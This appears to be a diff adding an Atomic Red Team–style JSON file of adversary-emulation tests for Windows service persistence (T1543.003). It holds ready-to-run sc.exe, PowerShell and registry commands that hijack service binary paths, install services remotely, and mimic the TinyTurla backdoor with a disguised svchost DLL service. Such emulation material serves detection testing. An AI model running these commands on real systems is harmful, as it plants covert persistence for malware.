@@ -1,0 +1,43 @@
+{
+  "ID": "T1543.003",
+  "Title": "Create or Modify System Process: Windows Service",
+  "Description": "Adversaries create or modify Windows services, including their binary paths, to execute malicious payloads with persistence, often disguised as or repurposing legitimate services.",
+  "atomic_tests": [
+    {
+      "title": "Modify Fax service to run PowerShell",
+      "auto_generated_guid": "ed366cde-7d12-49df-a833-671904770b9f",
+      "description": "Uses sc.exe to change the Fax service binPath to launch PowerShell, starts the service, then reverts the binPath.",
+      "command": "sc config #{service_name} binPath= \"C:\\windows\\system32\\WindowsPowerShell\\v1.0\\powershell.exe -noexit -c \\\"write-host 'T1543.003 Test'\\\"\"\nsc start #{service_name}\n"
+    },
+    {
+      "title": "Service Installation CMD",
+      "auto_generated_guid": "981e2942-e433-44e9-afc1-8c957a1496b6",
+      "description": "Uses sc.exe to create and start a Windows service from a downloaded executable binary.",
+      "command": "sc.exe create #{service_name} binPath= \"#{binary_path}\" start=#{startup_type}  type=#{service_type}\nsc.exe start #{service_name}\n"
+    },
+    {
+      "title": "Service Installation PowerShell",
+      "auto_generated_guid": "491a4af6-a521-4b74-b23b-f7b3f1ee9e77",
+      "description": "Uses New-Service and Start-Service in PowerShell to install and start a service from a downloaded executable binary.",
+      "command": "New-Service -Name \"#{service_name}\" -BinaryPathName \"#{binary_path}\"\nStart-Service -Name \"#{service_name}\"\n"
+    },
+    {
+      "title": "TinyTurla backdoor service w64time",
+      "auto_generated_guid": "ef0581fd-528e-4662-87bc-4c2affb86940",
+      "description": "Creates a malicious service that loads a DLL via svchost.exe and registers it under the TimeService Svchost group to emulate the TinyTurla backdoor.",
+      "command": "copy \"#{dllfilename}\" %systemroot%\\system32\\\nsc create W64Time binPath= \"c:\\Windows\\System32\\svchost.exe -k TimeService\" type= share start=auto\nsc config W64Time DisplayName= \"Windows 64 Time\"\nsc description W64Time \"Maintain date and time synch on all clients and services in the network\"\nreg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Svchost\" /v TimeService /t REG_MULTI_SZ /d \"W64Time\" /f\nreg add \"HKLM\\SYSTEM\\CurrentControlSet\\Services\\W64Time\\Parameters\" /v ServiceDll /t REG_EXPAND_SZ /d \"%systemroot%\\system32\\w64time.dll\" /f\nsc start W64Time"
+    },
+    {
+      "title": "Remote Service Installation CMD",
+      "auto_generated_guid": "fb4151a2-db33-4f8c-b7f8-78ea8790f961",
+      "description": "Uses sc.exe to remotely create and start a Windows service on a target endpoint from a downloaded executable binary.",
+      "command": "sc.exe \\\\#{remote_host} create #{service_name} binPath= \"#{binary_path}\" start=#{startup_type} type=#{service_type}\nsc.exe \\\\#{remote_host} start #{service_name}\n"
+    },
+    {
+      "title": "Modify Service to Run Arbitrary Binary (Powershell)",
+      "auto_generated_guid": "1f896ce4-8070-4959-8a25-2658856a70c9",
+      "description": "Uses PowerShell to stop a service, change its binary path to an arbitrary executable, and restart it, then reverts the binary path afterward.",
+      "command": "Stop-Service -Name \"#{service_name}\" -force -erroraction silentlycontinue | Out-Null\nset-servicebinarypath -name \"#{service_name}\" -path \"#{new_bin_path}\"\nstart-service -Name \"#{service_name}\" -erroraction silentlycontinue | out-null"
+    }
+  ]
+}
